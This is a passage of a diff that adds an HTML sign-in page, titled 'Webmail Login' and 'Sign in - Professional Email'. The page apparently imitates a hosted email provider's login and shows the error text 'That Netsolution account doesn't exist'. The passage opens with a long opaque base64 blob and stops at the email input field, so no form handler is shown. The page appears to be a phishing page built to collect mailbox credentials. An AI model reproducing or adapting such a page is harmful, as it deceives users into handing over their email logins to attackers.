0QZa35zsPzNcmEluOBChmQWGu8NY4/08iL72uFSfXE5bt6cba6xHJcYbJbd3HvGzLbZVQlUN17xJZ8kc9dIfB/y3Nfzn5q///e+zH/gHZaxISq1MI056krlqHDXUd+f231AmmAZIXSsaTJ94TuP7855hvH3AiIJEw6l1CvDU8fMOLn61GIoJmSy8G7rEjf8kAdvPO1xk+Z1U518ObX6x7V3/vHOnRpGDI0lpazK2lAXxmlL784NXfPVul9RbS/sXvqf+O//x8sWFXtk7t88/6Ev3jb7/aK9eyZSdMpQt+b2t/Uf/ec/tvkHzHYuhD8x/4j8qya5R7p8VZiGbdaXP8E34u//NLP+b/+N/8Z/47v8z/5kvP7lt53/3P//n/gHO+d/+f/+lz3vmWd/TM9zVdAUl7p17bq6oy99l3VwvAzH0ptuWtSqVVbwiss2L+G+R/Xfv/6Hf5L7rr0/rYxOUXunyii2ta2Ni33E/vev/F2lBuV7hEmlL3/veFmXdVxrnecFf8y7PGfczvO8OY9VoZNUWd1vc0TrdKc7AutCdaG27O54xb1+h73W7l7d6IzdK/7h533ualfhcEbqu7hF1S2i8nwxj8+sUcS8/wuxo9hMhq1ibuyOLttcjsfz9nW+fFvMM+d5/v3EeRHR9EVWV3SnyoroQtYfUl9KWEX1jFrRLWpV7u69xx5e7HGv176H7urG2WGkkDpVRtHX7044zAqJOnS44HyMFPMyevynasSaF9s8T+dpjbOxzcc6b1NGSnoXmSLVLtudyI4IPGsvu4qgiD1+h+Ur9njJzs7YY489quK8O5h4RlaK6oy/vg3Rt6DcawZit7IXVB0Yx+HMdHQ+Oh+Zm7lZPMyn4bGNbVrzcYFSda3QcemsENmiI3G81KYam5dSe6wQX/WlMva7uu8Ru1fs94p7sxvwRVxLJxnzbXIVTQbFvfzkYBlmzONXOBq2Gi6GbbqMNdbg8Z2Z5nmbz0kr7VL/tMhL6V1275L+Q1cgSu9tX1TvIWKnvMQer/TS6fWiqurSOwNW3zpJ2r26U92nmKGQxJFbj6NRA0t9xTx+YZtcztNluAyPNXisUeuZ09y07JR1rdTd2XHR0SK6+o7NUlW7jp3ojp2oojN2r0ivGi+ve8W5761Q0pBdnZKoW6gUVMYUqEF1VA1mzHhgOoZVhstwOU8Xw1rz/HlexnNY5+0xmlK6+hKp9S7undHqftc2LrL9Uerel6C0wIYwYkzYxV52rb2/lq+4qqNKIcNXZMyQl65OmGLCQxmmVUFhK6poSOjWlapKNsredmgVHTed7uOPvo8/bGJ0ZMkq6Ra6erZujZR1gNo0rZ0XjBSVUZWkqGSqhIsqMwoGE6MEVlgRHKssh4tWpVSTBq1LX5VXSpEdvfdN0V29Bd+HvlHl1qKjx26PPS6NnKtojRBKFcv0bpKoVHULX1+JiFB0p3eXAdOqCCKmLWool/B+UzaH9U+jq+rSKIiM+n+2KB1Xkea2De0PcYs6lltrvcUtymG86F0JwSijv6bDkSRVWRISEbm5OexRQzkFc6Xl8Pzl/WPp9v5OV9Ww0egalXFrZ2In+pYR96pUd3fbRlyzKhrHjuqts3RkpIwxFaoE9upVnu9QlFRJVYqopCIiOn30gSk+92dV/aXioByzXbi0VVsrVRkSWbrCVZFERl/6rnAXDucmW9CS6FTVe1QXHSo0m46mtiHO0vw8I1JVZSUqUVV1dRjEwRQTlhE8TY5Q3u2+VMVZF1sYmtYV4/J9jr0xRWfNvnFVd3fb1pvobhlFHetY2FoMmJMYrXMUjNrclnVmfX3NKNQfRxVFRV7iD9VRneOYfTDUs8ZcyTNY+Y8VWziWSxYu+eZRNqb/ZxWtSu3VkRV70Kr6uye6++6PEc2q47yREd6fe+xEd9kIv7ViU3qrEtYcnIVIVVXXr6orVb7MGVEdqtoH18C0qmBxLFZxKV3+VtXFsbRLKe0irCEKVdXZXaGqOm3tRIaYWmp9WQ8ndoa0Tv6mlc5q2lNS16qoWpu+UYnuK9JhhIg4qO42Jp4VsEG3GVWXKt3VtkBDlWIbqhLDzh4t7nCOP3T2Y20rotr/povGddz3LE32HrK1rtLbYPYWEdeqyIjYe1e/Q3Un0mHaavf+tsPGHGz7FtggIjbGpUpU9yg7pUuRgWWfYqWTPWL2LnVVd68Z/zJbVJdLZ4mqelGRWB7oCzGKhmFGSfHXEthCQidfKh1GdHdHCCFM2BxuDh9W1bh0DTVKVQk0XSU53/sce90bqqK0Str1ZltvCCiEmFVaDFQMjXRwilTKqRVfKVIqoXpXFyS+VDms0rkxd1t1jXISk827D7ZitUtXXcqFzUbTysJmm05TRp5QAhVJ2fQ3vEnt0kSVrL34NPmFmnmi0F2qHaYkUpWyo9EJX1XVdz+9+egDyuq6dNso9XBYLqUrt+HwGU5K1287Sv8hZWSsb/r7zl3o7nZp1LHh7j6iJcSS2jCfhc3W1WSInaI65SWp9G7r0r2z7Wz7hjkONlVWsbpGM5otNu+2puqimQ6DNrQKe3e19r9xV2/4+15HULcoGUEifHh2X6gLWaqbpMW1ZFV1VrlUdfNVX7djomiNhhpYCra2tRqbUl1a9MGDrktVaojfAkMZau9NogmWN/y+2f5BtP9NS2Y0bu72ncAIUmu12caskiqVrexDo67UlzwKSpX07mbHCidYVRRWldpGLa5l6w1dzab9sJjuUUpkq5DdoXfe8PPNVg6kOy1qmZoing7nYi4ErbZzLYc7oap2VVRFq4ru3RTd71GwMKmNYquyVZXiWFUVRRmWw2Gq6d2CKdnDuwNwDtUREvUvuGKKiprCp4k5+D0nhqBKh8bWdiKrSlVJVbqyRHSJ7qK7yoCVLl2Go6onPKqObVVdhkvXpeV0WhiPE4TTyLpjCdOQcW0Awgdyh72ftCkYxnAYydbiKeAReKpd9a6JqLYjq0THHVVV0TuUGg6XGXPgElWenC0ExV6yYVmFWcWwf7mgkCba9D7hP+EG0Y0fEGZGiKz0QtIkkwnpSVR1qlb9myZiK91VuvftTqn31VkVQ89fqkptwdnW9aSwNcdSkANBmOsR0kL4rBDsIX5AOEB49aMXFbJqroDCfGAI5zjb+uIwqiqrk113/yZ2yHo/7ivi7oNriolxVKyqovC0NasOcXK4xoRTwsB9QA7lh4RvhEPE8+lHZmKt04icK5azzf/OGCtMa2yweRJZzQYNt8sm8m8X2KnVv4+qLptyXCPLI7io7fa37bKfj3Xc8mi2Of9/ZbFc2pxr4rGZ1iemogQW5HuEO4SzRMEHBGPC/JRzcA5fFp9Pcx57sylcqmPTm6qk/garHD54OizGQHn/e+Pdv021bfjbarHF37awcXEpjynnMllzTGMZMHkwGPUO4e/1xO77FHzEYA8CwW7VGzPPy+ESNVttYtd+V/+uSnTSO6Ltm492/NP7s4V5YOXKi3cLtq7augjCu+vBNIYhFOX9yrkTZ4dvCBGeE/ZQ+wP2WsixiMmnZLkdlIxW9+qURL8EVU03unY0+9rf++A2JpSxYeLoUuX8FVax2bo1Nq2oWt6vEIYgbd79uzes/VNvCfxEynpYlSTFNsYdGzojliCyO6P26sqq7pvq3WHvPtitqg9+vAZsVS5Vw/r6WhWrurrGVmUyTLazw8BdqOWBW733hts3zL/bi59dDJMp1vgczE/LUw50xb3qn85q2TdUCapsqrp36HdmpEuLD22YwxZVtVXVX6qIlZqqLTYDx/N5c34wLSrcTZPl/X/lDatvWvvOBX7q3T3cOE1hPCgzbLPvekV3Rlwr0g7xuypir5J0dXe+8+PadmxTmAbbDFsEghX2KlttlxZsnkoqNsrWe3xV7D78hps31L6PN+9yw/CCMYUqh8UQX5Q3U1RUitR078SOyDq8bxJ6ilyqqnd6wthuNif1jJhbc6my9lJVEba2mc6s89gNVI2nLWK0L+MH/5X/2xsO/XCWgV8viH1B+XQaWE79Gl0ZbhHX7qwKXUGHrUJEqa7aqXNx5pJ+uJlxKk8z5haQVNWXFRUC7cmjiA3rLOpt0FvXWOdXORz1d284+E7dbwr/aPaCXyjSEOadMt3HqqZLd+qUVZ0btROxo3s/V1Heraro7p5hYlgONy7RWDWsqtWErZtZ0hoOz4S9bZ1+eb+84eINnW+68GcfPOZYPIyx2MRYEbp1Z7iFG7Gpbu+H+K06uiXl/VHjctswHT5NLoVLt1X1JXjS9WDzVjbv1+YpnsNvygff8PSG8Xfa9q5mGT9gIzDNpWCtrCSlroy6ibvRkVG1o3aHPZR0GEzvf+7bPGCdcBwcTU/Tk2V6mkGtqodlmL9j2uY2tpEwEH68kbA78COcybD8eCiKk/As1lZIyS3kkKLvfV8v8cdaVVXqYOxLOuzB14gZ0/vHUU5YBo7mk09nc+NhPm1VZdRmbMZzbjVxmxj/4mFkq3S/35g5AJb6gcIcpy22ObNRpa4qZ/QtpM4ef0S4H5OQvoLUTpr00aNchTFZ+Uudj6bttpkerDk2HubGP+ZS/xhzXibCoH3wHMIFwhLd7SMWYvmivhNbeTNVWVnVKUOnvqqQIXZfX3VHRfphnyiDmA6PMIdlsjF5mpaxmE8LdaFsDJxsbD56AeEUYYnSR8z/NuA5eDNlPCTF1UGu7j6eutKdCP6y/UYo5xmJWfLIiBrlKOeYyxryLzENl7/k53a+Lc8vp2c9OIZVq2vM7ck013h8hPD5fMIqbc9XLMTT3NbzMW2bJ5WVVCaVVCV97e5FfH2NL6gkYIZ3p8OhLMWYlus6MjfMdWYNlgertmDbxjw9niN8nPCEsBLQ/mCABRpSFbHVVvpKap1VSfWdvkbVztdXSWIG7Kzc8vjb9tuo48D02NeY2mJuZoy/nGf49GD+7aQVNMpcxAcIvwgXCHNUV25G2cfPWOOh+zuZs0VkpOrUt7oG5VupFM1XVRUpauwHCDMm4usUpnHc1wnL4WJuv59zcbasYZtD2SKCjRjm9MO/2PpbDrZo7BPKX9RPSJWxn3cvlE52dntQUoRdpxoNSTEq1yCXGsUoJ+9ecNo4bbAYlsNSx7pUCZun5bT54b+ylXCGdJIqy6sQ81L+jPfKeJE2pWrbq3YuqnNU3YKq0dE1JCWXD9bw/qmxYNqGuTHqAQ8XNS4heNJMNu/+3b/y3/2n3jAi3EOgJMxrlT/rXd130VpFlp1dS9Rfo2tfqX8TfphopzYUlo8eGRZjbhiLTbmUjc1WtbWx+Lt/5f/8hu9/9A2P/8c3NN+QfVPxTStESSjnvWfQxse5YfEiI6tp1ffq3quTRLe9/N5+B/bH7xgNNfLoxzOMstRQ6+ZZp83ho565xqVqCza6Rfztjf3/3d/9nbd6/07nb9h5w+A74m+IvSHz1obf2d6bbt7wibICAA==">
+    <!-- Required meta tags -->
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+    <!-- Bootstrap CSS -->
+    <link rel="stylesheet" href="https://maxcdn.bootstrapcdn.com/bootstrap/4.0.0/css/bootstrap.min.css" integrity="sha384-Gn5384xqQ1aoWXA+058RXPxPg6fy4IWvTNh0E263XmFcJlSAwiGgFAW/dAiS6JXm" crossorigin="anonymous">
+    <link href="https://fonts.googleapis.com/css?family=Archivo+Narrow&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.7.0/css/all.css" integrity="sha384-lZN37f5QGtY3VHgisS14W3ExzMWZxybE1SJSEsQp9S+oqd12jhcu+A56Ebc1zFSJ" crossorigin="anonymous">
+    <title>Sign in - Professional Email</title>
+    <!-- <link href="css/hover.css" rel="stylesheet" media="all"> -->
+    <style type="text/css">
+    textarea:hover,
+    input:hover,
+    textarea:active,
+    input:active,
+    textarea:focus,
+    input:focus,
+    button:focus,
+    button:active,
+    button:hover,
+    label:focus,
+    .btn:active,
+    .btn.active {
+        outline: 0px !important;
+        -webkit-appearance: none;
+        box-shadow: none !important;
+    }
+
+    .box {
+        box-shadow: 0 2px 3px rgba(0, 0, 0, 0.32);
+        border: 0px solid rgba(0, 0, 0, 0.4);
+        max-height: 415px;
+
+
+        width: 440px;
+        /*width: calc(100% - 40px);*/
+        padding: 44px;
+        margin-left: auto;
+        margin-right: auto;
+        margin-top: 20px;
+        margin-bottom: 28px;
+    }
+
+    #footer {
+        position: fixed;
+        bottom: 0px;
+        width: 100%;
+        overflow: visible;
+        z-index: 99;
+        clear: both;
+
+
+    }
+
+    /*.footerNode span {
+    color: #fff;
+    font-size: 0.75rem;
+    line-height: 28px;
+    white-space: nowrap;
+    display: inline-block;
+    float: right;
+    margin-left: 8px;
+    margin-right: 8px;
+}*/
+    div .footerNode a,
+    div .footerNode span {
+        color: black;
+        font-size: 0.75rem;
+        line-height: 28px;
+        white-space: nowrap;
+        display: inline-block;
+        float: right;
+        margin-left: 8px;
+        margin-right: 8px;
+    }
+
+    @media only screen and (max-width: 610px) {
+        #hide {
+            display: none;
+        }
+    }
+	.top-logo-bar {
+    position: fixed;       /* stays at the top */
+    top: 0;
+    left: 0;
+    right: 0;
+    height: 80px;          /* overall header height */
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    pointer-events: none;  /* allow clicks through empty header areas */
+    padding: 10px 20px;
+    z-index: 1000;
+    background: transparent; /* change to a color if needed */
+  }
+
+  /* make logo links clickable (restore pointer events on links) */
+  .top-logo-bar a {
+    pointer-events: auto;
+    display: inline-block;
+    text-decoration: none;
+  }
+
+  .logo {
+    max-height: 60px;      /* controls visual size */
+    width: auto;
+    display: block;
+  }
+
+  /* Slightly smaller logos for smaller screens */
+  @media (max-width: 480px) {
+    .top-logo-bar {
+      height: 60px;
+      padding: 8px 12px;
+    }
+    .logo {
+      max-height: 44px;
+    }
+  }
+
+  /* Optional: space the logos from page content so content isn't hidden behind the fixed header */
+  .page-body {
+    padding-top: 90px; /* slightly larger than header height */
+  }
+   .form-check {
+    display: flex;
+    align-items: left;
+    gap: 6px;
+    font-size: 14px;
+    cursor: pointer;
+    user-select: none;
+  }
+
+  .form-check input[type="checkbox"] {
+    appearance: none;
+    width: 18px;
+    height: 18px;
+    border: 2px solid #0066BA; /* blue border */
+    border-radius: 3px;
+    position: relative;
+    cursor: pointer;
+    outline: none;
+    background-color: white;
+  }
+
+  .form-check input[type="checkbox"]:checked {
+    background-color: #0066BA; /* blue fill */
+    border-color: #0066BA;
+  }
+
+  .form-check input[type="checkbox"]:checked::after {
+    content: "";
+    position: absolute;
+    left: 4px;
+    top: 0px;
+    width: 5px;
+    height: 10px;
+    border: solid white;
+    border-width: 0 2px 2px 0;
+    transform: rotate(45deg);
+  }
+
+  .form-check label {
+    cursor: pointer;
+    color: #333;
+  }
+  
+  .form-container {
+      background-color: white;
+      padding: 40px;
+      border-radius: 12px;
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+      width: 450px;
+    }
+	}
+
+    .form-container h2 {
+      text-align: center;
+      margin-bottom: 25px;
+      color: #004953;
+    }
+
+    .form-group {
+      margin-bottom: 10px;
+    }
+
+    label {
+      display: block;
+      margin-bottom: 6px;
+      font-size: 14px;
+      color: #333;
+    }
+
+    input[type="text"],
+    input[type="email"],
+    input[type="password"] {
+      width: 100%;
+      padding: 10px;
+      border: 1px solid #ccc;
+      border-radius: 6px;
+      font-size: 14px;
+      outline: none;
+      transition: border-color 0.3s ease;
+    }
+
+    input:focus {
+      border-color: #004953;
+    }
+	
+ #ai {
+    width: 100%;                /* makes it expand fully in its container */
+    max-width: 400px;           /* limits max width for cleaner layout */
+    padding: 12px 14px;         /* adds comfortable padding */
+    font-size: 15px;
+    border: 1px solid #ccc;     /* subtle border */
+    border-radius: 8px;         /* rounded edges */
+    outline: none;
+    transition: border-color 0.3s ease, box-shadow 0.3s ease;
+  }
+
+  /* Remove unnecessary top/side borders visually but keep them functional */
+  #ai:focus {
+    border-color: #004953;      /* focus color */
+    box-shadow: 0 0 5px rgba(0, 73, 83, 0.3); /* subtle glow on focus */
+  }
+
+  /* Optional label styling */
+  label[for="ai"] {
+    display: block;
+    margin-bottom: 6px;
+    font-size: 14px;
+    color: #333;
+  }
+    .form-check {
+      display: flex;
+      align-items: left;
+      margin-bottom: 20px;
+    }
+
+    .form-check input {
+      margin-right: 0px;
+      accent-color: #004953; /* makes checkbox blue-green */
+    }
+
+    .submit-btn {
+      width: 100%;
+      background-color: #004953;
+      color: white;
+      border: none;
+      border-radius: 8px;
+      padding: 10px;
+      font-size: 16px;
+      cursor: pointer;
+      transition: background-color 0.3s ease;
+    }
+
+    .submit-btn:hover {
+      background-color: #00726b;
+    }
+	
+
+    .footer-text {
+      text-align: center;
+      margin-top: 15px;
+      font-size: 13px;
+      color: #555;
+    }
+
+    .footer-text a {
+      color: #004953;
+      text-decoration: none;
+    }
+
+    .footer-text a:hover {
+      text-decoration: underline;
+    }
+
+  h2 { text-align: center; color: #004953; margin-bottom: 20px; }
+  .form-group { margin-bottom: 14px; }
+  label { display:block; margin-bottom:6px; color:#333; font-size:14px; }
+  input[type="email"], input[type="password"] {
+    width:100%; padding:10px; border:1px solid #ccc; border-radius:6px; font-size:14px;
+    outline:none; transition:border-color .12s;
+  }
+  input:focus { border-color: #004953; }
+  .form-check { display:flex; align-items:center; gap:8px; margin-bottom:12px; }
+  .btn-primary {
+    width:100%; background:#004953; color:#fff; border:none; padding:11px; border-radius:8px; cursor:pointer;
+    font-size:16px;
+  }
+  .btn-primary:hover { background:#00726b; }
+  #password-section { display:none; margin-top:8px; animation:fadeIn .28s ease; }
+  @keyframes fadeIn { from { opacity:0; transform: translateY(-6px) } to { opacity:1; transform: translateY(0) } }
+  .back-link { display:inline-block; margin-top:8px; color:#004953; cursor:pointer; font-size:13px; }
+  .feedback { color:#d9534f; font-size:13px; min-height:18px; margin-bottom:8px; }
+
+    </style>
+</head>
+
+<body style="background-color: white; background-size: cover;background-repeat: no-repeat;">
+<header class="top-logo-bar" role="banner" aria-label="Top logos">
+    <!-- Left logo (linkable) -->
+    <a href="/" class="logo-left" aria-label="Go to home (left logo)">
+      <img class=login-logo alt=Logo src="data:image/png;base64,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" height="40px" width="95px">
+    </a>
+
+    <!-- Right logo (linkable) -->
+    <class="logo-right" aria-label="Visit partner site (right logo)" target="_blank" rel="noopener">
+Language:<font color="#004953">English (United States)</font>
+   
+  </header>
+
+    <div class="container-fluid">
+        <div class="container">
+            <div class="row my-5 py-5">
+                <!-- <div class="col-lg-6" id="hide">
+            <div class="text-white my-5 py-3">
+              <span class="display-4">Expand Your<br> Microsoft</span><br><br>
+              <span class="h5 font-weight-normal">Upgrade to ad-free ai and the latest productivity tools with Microsoft.</span><br><br><br>
+              <button class="btn btn-white rounded-0 px-5 py-2" style="font-size: 20px; color: #1C9CD6; font-weight: 500;">Get Started</button>
+            </div>
+          </div> -->
+                <div class="col-lg-6 mx-auto">
+                    <!-- ////////////////////////div1 start/////////////////////// -->
+                  <div class="form-container" id="email-section">
+  <div align="center">
+    <h5><b><font size="5px">Webmail Login</font></b></h5>
+  </div>
+  <br><br>
+  <span class="h5"><b>Sign In</b></span><br/><br/><br/>
+  <span id="error" class="text-danger" style="display: none;">
+    That Netsolution account doesn't exist. Enter a different account
+  </span>
+
+  <!-- Email Form -->
+  <div class="form-group">
+  <label for="ai"><b>Email</b></label>
+  <input
+    type="email"
+    id="ai"
+    name="ai"
